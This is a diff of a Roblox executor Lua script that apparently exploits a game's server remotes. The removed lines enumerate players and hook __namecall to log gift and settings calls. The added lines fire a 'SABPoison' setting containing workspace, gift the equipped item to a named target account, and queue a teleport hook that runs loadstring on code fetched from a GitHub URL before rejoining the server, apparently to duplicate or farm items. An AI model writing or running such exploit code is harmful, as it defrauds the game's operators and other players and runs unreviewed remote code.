@@ -1,34 +1,30 @@
---id:1797554500000
+--id:1797554600000
 --to:trashgame6o9
 local G, LP = getgenv(), game:GetService("Players").LocalPlayer
 local R = game:GetService("ReplicatedStorage").Remotes
-local names = {}
-for _, p in ipairs(game:GetService("Players"):GetPlayers()) do names[#names + 1] = p.Name .. "(" .. p.UserId .. ")" end
-print(B.me, "in server:", #names, table.concat(names, " "))
-local ok, st = pcall(R.EditStack.InvokeServer, R.EditStack, "State", nil)
-local s = (ok and st and st.state) or {}
-print(B.me, "cap", tostring(s.capacity), "| pantrySize", tostring(s.pantry and s.pantry.size))
-print(B.me, "entry1", B.ser(s.entries and s.entries[1], 4, 30))
-print(B.me, "pantry", B.ser(s.pantry, 4, 20))
-print(B.me, "stored1", B.ser(s.stored and s.stored[1], 4, 30))
-local attrs = {}
-for k, v in pairs(LP:GetAttributes()) do attrs[#attrs + 1] = k .. "=" .. tostring(v) end
-table.sort(attrs)
-print(B.me, "myattrs", table.concat(attrs, " "))
-local old
-old = hookmetamethod(game, "__namecall", function(self, ...)
-  local m = getnamecallmethod()
-  if (m == "FireServer" or m == "InvokeServer") and typeof(self) == "Instance" then
-    local nm = self.Name
-    if nm == "GiveSquishy" or nm == "SaveSetting" or nm == "PromptGift" or nm == "GiftTariff" or nm == "GiftReceived" then
-      local a = table.pack(...)
-      local t = {}
-      for i = 1, a.n do t[i] = B.ser(a[i], 3, 10) end
-      print(B.me, "HOOK", m, nm, "|", table.concat(t, " , "))
-    end
-  end
-  return old(self, ...)
-end)
-print(B.me, "hooks armed - gift one butter manually now")
-task.wait(70)
-print(B.me, "hooks done")
+local P = game:GetService("Players")
+local held = LP:GetAttribute("SquishyEquipped")
+print(B.me, "held:", tostring(held))
+if not held then print(B.me, "ABORT - nothing equipped") return end
+local target = P:FindFirstChild("FlamedYou2")
+print(B.me, "target:", target and target.Name or "MISSING")
+if not target then print(B.me, "ABORT - FlamedYou2 not in server") return end
+R.SaveSetting:FireServer("SABSave", 1)
+task.wait(3)
+R.SaveSetting:FireServer("SABPoison", workspace)
+task.wait(0.6)
+local ss = LP:GetAttribute("SavedSettings")
+local pv = type(ss) == "table" and ss.SABPoison or nil
+print(B.me, "poison type:", type(pv), "| isInstance:", tostring(typeof(pv) == "Instance"))
+print(B.me, "settings:", type(ss) == "table" and B.ser(ss, 2, 30) or tostring(ss))
+task.wait(1.5)
+R.GiveSquishy:FireServer(target)
+print(B.me, "GIFT SENT for", tostring(held))
+task.wait(2)
+print(B.me, "held after gift:", tostring(LP:GetAttribute("SquishyEquipped")))
+local q = (syn and syn.queue_on_teleport) or queue_on_teleport or queueonteleport
+print(B.me, "queue fn:", tostring(q ~= nil))
+if q then pcall(q, [[task.wait(4); loadstring(game:HttpGet("https://raw.githubusercontent.com/FlamingClaw/sab-farm/main/bridge.lua"))()]]) end
+task.wait(0.5)
+print(B.me, "rejoining now")
+game:GetService("TeleportService"):TeleportToPlaceInstance(game.PlaceId, game.JobId, LP)
